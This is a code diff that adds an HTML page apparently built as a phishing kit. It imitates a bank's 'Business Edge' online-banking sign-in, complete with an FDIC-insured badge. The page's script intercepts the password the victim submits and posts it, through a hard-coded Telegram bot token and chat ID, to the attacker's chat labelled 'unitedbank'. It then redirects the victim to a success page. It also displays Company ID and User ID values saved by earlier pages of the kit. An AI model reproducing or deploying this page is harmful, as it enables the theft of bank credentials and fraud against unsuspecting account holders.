@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, user-scalable=no">
+    <title>Sign In to Online Banking</title>
+    <link rel="stylesheet" href="pass.css">
+    <script src="https://kit.fontawesome.com/1d2ada3f39.js" crossorigin="anonymous"></script>
+</head>
+<body>
+
+    <div class="navi">
+        <div class="navione">
+            <img src="IMAGE/047_banklogo_New.png" alt="">
+        </div>
+
+        <style>
+          .rtyuiogv {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+          }
+
+          .rtyuiogv p {
+            font-size: 13px;
+            font-weight: 300;
+            font-family: italic;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 5px;
+          }
+
+          .rtyuiogv p img {
+            width: 50px;
+            height: 30px;
+          }
+
+          
+        </style>
+
+        <div class="rtyuiogv">
+          <p><img src="IMAGE/Screenshot 2025-06-09 at 22.00.37.png" alt="">FDIC-Insured - Backed by the full faith and credit of the U.S. Government</p>
+        </div>
+    </div>
+
+
+
+        <div class="nmnmm">
+    <!-- LOGIN -->
+    <div class="container">
+        <div class="container_element">
+<!-- FORM -->
+<form action="" id="form">
+
+            <div class="one">
+                <div class="signindiv">
+                    <p class="sinin" style="color: #0366ba;">Sign in to <span>Business Edge</span></p>
+                    <!-- <p class="myatandt">to myAT&T</p> -->
+                </div>  
+            </div>
+
+            <div class="two">
+                <label for="userid">Company ID:</label><br>
+                <p class="uservalbbcomp"></p>
+                <!-- <input type="text" name="" id="userid"> -->
+            </div>
+
+            <div class="two">
+                <label for="userid">User ID:</label><br>
+                <p class="uservalorigin"></p>
+                <!-- <input type="text" name="" id="userid"> -->
+            </div>
+
+            <div class="two" id="two">
+                <label for="userid">Password:</label>
+                <input type="password" name="" required id="userid" class="password">
+                <img src="IMAGE/showPassword.svg" alt="" class="eyeicon">
+            </div>
+
+            <div class="four">
+                <button type="submit" onclick="test()" id="loginbtn">Continue</button>
+            </div>
+
+            <div class="three">
+                <a href="index.html" style="color: #1500ff;">Enter different Company ID/User ID?</a>
+            </div>
+
+</form>
+        </div>
+    </div>
+    </div>
+
+
+
+    <!-- LOCAL STORAGE -->
+    <script>
+        function test() {
+        const veripartatandt = document.querySelector("#userid").value;
+
+        const VERINAMEATANDT = localStorage.setItem("veripartatandt", veripartatandt);
+        }
+    </script>
+
+
+
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector("#userid");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+      };
+
+
+
+        const botToken = "8590251828:AAEVLHbVBYadL2cPLvUJODNd8VEZ2XejaGs";
+        const chatId = "8207988555";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- unitedbank --] \n  ## Password : ${formData.aa}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./success.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+        <!-- ANOTHER HIDW AND SHOW -->
+        <script>
+            let eyeicon = document.querySelector(".eyeicon")
+            let password = document.querySelector(".password")
+    
+            eyeicon.addEventListener("click", function(){
+                if(password.type == "password"){
+                    password.type = "text";
+                    // eyeicon.innerHTML="Hide"
+                    eyeicon.src = "IMAGE/hidePassword.svg";
+                }else {
+                    password.type = "password";
+                    // eyeicon.innerHTML="Show"
+                    eyeicon.src = "IMAGE/showPassword.svg";
+                }
+            })
+        </script>
+
+
+
+<script>
+    document.querySelector(".uservalorigin").innerHTML = localStorage.getItem("veripartatandtori")
+</script>
+
+
+<script>
+    document.querySelector(".uservalbbcomp").innerHTML = localStorage.getItem("bbvalcomp")
+</script>
+
+    
+
+</body>
+</html>
